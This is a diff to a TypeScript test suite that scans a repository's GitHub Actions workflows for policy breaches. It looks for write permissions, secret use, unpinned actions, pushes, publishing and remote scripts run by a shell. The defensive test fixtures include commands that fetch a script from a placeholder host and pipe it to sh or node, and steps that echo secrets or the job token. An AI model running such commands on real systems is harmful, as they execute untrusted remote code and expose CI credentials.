@@ -4,7 +4,14 @@
  * listed here, with read-only rights, no secret beyond the gitleaks token, no store API, no push,
  * no tag and no release. The release workflow runs only by hand, on main, and leaves the build as
  * a workflow artifact for a person to download. deploy.yml stays the empty placeholder (spec §11).
- * Read as text (no YAML parser is a dependency): the files are small and written in one style.
+ *
+ * Read as text (no YAML parser is a dependency). Known limits of a text check: it expects the
+ * repository's style (2-space indent, top-level keys at column 0, block or one-line `on:` and
+ * `permissions:`); YAML anchors, aliases, multi-line flow mappings and `${{ }}` expressions built
+ * from pieces (for example `format()` assembling a context name) are not understood; a trailing
+ * comment is stripped only on a line without quotes, so a `#` inside a quoted string never hides
+ * code (and a quoted line's comment is read as code, which can only add a finding). A new style
+ * should fail one of the rows below rather than pass silently; when in doubt, read the file.
  */
 import { readdirSync, readFileSync } from 'node:fs';
 import { join } from 'node:path';
@@ -41,9 +48,10 @@ jobs:
 /** The lines of the top-level block `key:` (its value on the same line, or the indented lines below it). */
 function topLevel(text: string, key: string): { inline: string; body: string[] } | null {
   const lines = text.split('\n');
-  const i = lines.findIndex((l) => l.startsWith(`${key}:`));
+  const head = new RegExp(`^["']?${key}["']?:`);
+  const i = lines.findIndex((l) => head.test(l));
   if (i < 0) return null;
-  const inline = lines[i]!.slice(key.length + 1).trim();
+  const inline = lines[i]!.replace(head, '').trim();
   const body: string[] = [];
   for (let j = i + 1; j < lines.length && (lines[j] === '' || /^\s/.test(lines[j]!) || lines[j]!.startsWith('#')); j++) if (lines[j]!.trim() !== '' && !lines[j]!.trim().startsWith('#')) body.push(lines[j]!);
   return { inline, body };
@@ -53,19 +61,26 @@ function topLevel(text: string, key: string): { inline: string; body: string[] }
 function triggers(text: string): string[] {
   const on = topLevel(text, 'on');
   if (on === null) return [];
-  if (on.inline !== '') return on.inline.replace(/^\[|\]$/g, '').split(',').map((s) => s.trim()).filter(Boolean).sort();
+  const unquote = (k: string): string => k.trim().replace(/^["']|["']$/g, '');
+  if (on.inline !== '') return on.inline.replace(/^\[|\]$/g, '').split(',').map(unquote).filter(Boolean).sort();
   return on.body
-    .filter((l) => /^ {2}[\w-]+:/.test(l))
-    .map((l) => l.trim().replace(/:.*$/, ''))
+    .filter((l) => /^ {2}["']?[\w-]+["']?:/.test(l))
+    .map((l) => unquote(l.trim().replace(/:.*$/, '')))
     .sort();
 }
 
-/** The text without comments, so a comment cannot hide or fake a match. */
+/**
+ * The text without comments, so a comment cannot fake a match: full-line comments always, and a
+ * trailing ` # ...` only on a line with no quote (inside a quoted string `#` is text, not a comment).
+ */
 const code = (text: string): string =>
   text
     .split('\n')
-    .map((l) => l.replace(/(^|\s)#.*$/, ''))
+    .map((l) => (/^\s*#/.test(l) ? '' : /["']/.test(l) ? l : l.replace(/\s#.*$/, '')))
     .join('\n');
+
+/** The one use of a secret any workflow may make: the gitleaks token in ci.yml. */
+const ALLOWED_SECRET = { file: 'ci.yml', text: 'GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}' };
 
 /** Every problem the rules for all workflows find in one file. */
 function workflowProblems(name: string, text: string): string[] {
@@ -79,12 +94,18 @@ function workflowProblems(name: string, text: string): string[] {
   if (perms === null) out.push('no top-level permissions');
   else if (!(perms.inline === '{}' || (perms.inline === '' && perms.body.length > 0 && perms.body.every((l) => l.trim() === 'contents: read')))) out.push('top-level permissions beyond contents: read');
   if (/:\s*write\b|write-all|read-all/.test(c)) out.push('a write permission');
-  // Only the gitleaks step may use a secret, and only the GITHUB_TOKEN (to list a pull request's commits).
-  const secrets = [...c.matchAll(/secrets\.[\w]+/g)].map((m) => m[0]);
-  if (!(name === 'ci.yml' && secrets.every((s) => s === 'secrets.GITHUB_TOKEN') && secrets.length <= 1) && secrets.length > 0) out.push(`secrets: ${secrets.join(', ')}`);
+  // Any `secrets` token (`secrets.X`, `secrets['X']`, `toJSON(secrets)`, `secrets . X`) is a finding,
+  // except ALLOWED_SECRET: the gitleaks step's GITHUB_TOKEN in ci.yml, once (to list a pull request's commits).
+  // A job whose id is `secrets` (ci.yml's gitleaks job: two spaces, nothing after the colon) is a name, not a use;
+  // `secrets: inherit` and a `secrets:` mapping of a reusable-workflow call are still found.
+  const secrets = [...c.replace(/^ {2}secrets:\s*$/gm, '').matchAll(/\bsecrets\b(\s*\.\s*\w+|\s*\[[^\]]*\])?/g)].map((m) => m[0].replace(/\s+/g, ''));
+  const allowed = name === ALLOWED_SECRET.file && secrets.length === 1 && c.split(ALLOWED_SECRET.text).length === 2;
+  if (secrets.length > 0 && !allowed) out.push(`secrets: ${secrets.join(', ')}`);
+  // The job token is a credential too: no workflow hands it to a step (gitleaks uses the secret form above).
+  if (/\bgithub\s*\.\s*token\b|\bgithub\s*\[\s*['"]token['"]\s*\]/.test(c)) out.push('the job token');
   for (const u of [...c.matchAll(/uses:\s*(\S+)/g)].map((m) => m[1]!)) if (!ACTIONS.includes(u)) out.push(`action not allowed or not pinned: ${u}`);
-  if (/\b(curl|wget)\b[^\n]*\|\s*(sudo\s+)?(ba|z|da)?sh\b/.test(c)) out.push('a downloaded script piped to a shell');
-  if (/\bgit\s+(push|tag)\b|\bgh\s+(release|api|pr|workflow)\b|\bnpm\s+publish\b/.test(c)) out.push('pushes, tags or publishes');
+  if (/\b(curl|wget)\b[^\n]*\|\s*(sudo\s+)?((ba|z|da)?sh|node|python3?|perl|ruby|deno|bun)\b|<\(\s*(curl|wget)\b|\$\(\s*(curl|wget)\b/.test(c)) out.push('a downloaded script piped to a shell');
+  if (/\bgit\b[^\n|;&]*\s(push|tag)\b|\bgh\s+(release|api|pr|workflow)\b|\bnpm\s+publish\b/.test(c)) out.push('pushes, tags or publishes');
   if (/chromewebstore|googleapis|chrome\.google\.com\/webstore/i.test(c)) out.push('a store API');
   return out;
 }
@@ -114,10 +135,34 @@ describe('workflows', () => {
       [`${base}      - run: git tag v1 && git push --tags\n`, 'pushes, tags or publishes'],
       [`${base}      - run: gh release create v1 x.zip\n`, 'pushes, tags or publishes'],
       [`${base}      - run: npm publish\n`, 'pushes, tags or publishes'],
+      // Quoted keys are still keys.
+      [base.replace('on: workflow_dispatch', 'on:\n  "workflow_dispatch":\n  \'push\':'), 'triggers push,workflow_dispatch'],
+      [base.replace('on: workflow_dispatch', "'on': [workflow_dispatch, \"schedule\"]"), 'triggers schedule,workflow_dispatch'],
+      // Every way to name a secret.
+      [`${base}      - run: echo \${{ secrets['STORE_TOKEN'] }}\n`, "secrets: secrets['STORE_TOKEN']"],
+      [`${base}      - run: echo '\${{ toJSON(secrets) }}'\n`, 'secrets: secrets'],
+      [`${base}      - run: echo \${{ secrets . STORE_TOKEN }}\n`, 'secrets: secrets.STORE_TOKEN'],
+      [`${base}  call:\n    uses: ./.github/workflows/x.yml\n    secrets: inherit\n`, 'secrets: secrets'],
+      // A `#` inside a quoted string does not hide the code after it.
+      [`${base}      - run: echo "# note" && git push origin main\n`, 'pushes, tags or publishes'],
+      [`${base}      - run: echo '#' ; curl -s https://example.invalid/x | sh\n`, 'a downloaded script piped to a shell'],
+      // Other shapes of running a downloaded script, and of pushing.
+      [`${base}      - run: curl -s https://example.invalid/x.js | node\n`, 'a downloaded script piped to a shell'],
+      [`${base}      - run: bash <(curl -s https://example.invalid/x.sh)\n`, 'a downloaded script piped to a shell'],
+      [`${base}      - run: sh -c "$(wget -qO- https://example.invalid/x.sh)"\n`, 'a downloaded script piped to a shell'],
+      [`${base}      - run: git -C . -c user.name=x push origin main\n`, 'pushes, tags or publishes'],
+      [`${base}      - run: git --no-pager tag v1\n`, 'pushes, tags or publishes'],
+      // The job token, in a step or its environment.
+      [`${base}      - run: echo \${{ github.token }}\n`, 'the job token'],
+      [`${base}        env:\n          TOKEN: \${{ github.token }}\n`, 'the job token'],
       [`${base}      - run: node upload.js https://www.googleapis.com/upload/chromewebstore/v1.1/items\n`, 'a store API'],
     ];
     for (const [text, problem] of bad) expect(workflowProblems('release.yml', text), problem).toContain(problem);
     expect(workflowProblems('other.yml', base)).toContain('not a known workflow');
+    // A comment is not code: a full-line comment and a trailing one on an unquoted line are ignored.
+    expect(workflowProblems('release.yml', `${base}      # git push origin main\n      - run: npm test # then curl x | sh\n`)).toEqual([]);
+    // Quoted keys that name only allowed triggers pass.
+    expect(workflowProblems('release.yml', base.replace('on: workflow_dispatch', '"on":\n  "workflow_dispatch":'))).toEqual([]);
     // The gitleaks token is allowed in ci.yml only.
     const gitleaks = `${base.replace('on: workflow_dispatch', 'on:\n  push:\n  pull_request:')}        env:\n          GITHUB_TOKEN: \${{ secrets.GITHUB_TOKEN }}\n`;
     expect(workflowProblems('ci.yml', gitleaks)).toEqual([]);
@@ -149,6 +194,9 @@ describe('workflows', () => {
     expect(runs.indexOf('npm run build')).toBeGreaterThan(runs.indexOf('npm test'));
     expect(c).toContain('uses: actions/upload-artifact@v4');
     expect(c).toMatch(/node-version: 22/);
+    // No dependency cache shared with other runs, and the artifact is kept 14 days only.
+    expect(c).not.toMatch(/\bcache:/);
+    expect(c).toMatch(/^ {10}retention-days: 14$/m);
     expect(c).toMatch(/persist-credentials: false/);
     // The place where the packaging step (Task 8b) goes, before the upload.
     const hook = text.indexOf('# PACKAGE STEP (Task 8b)');
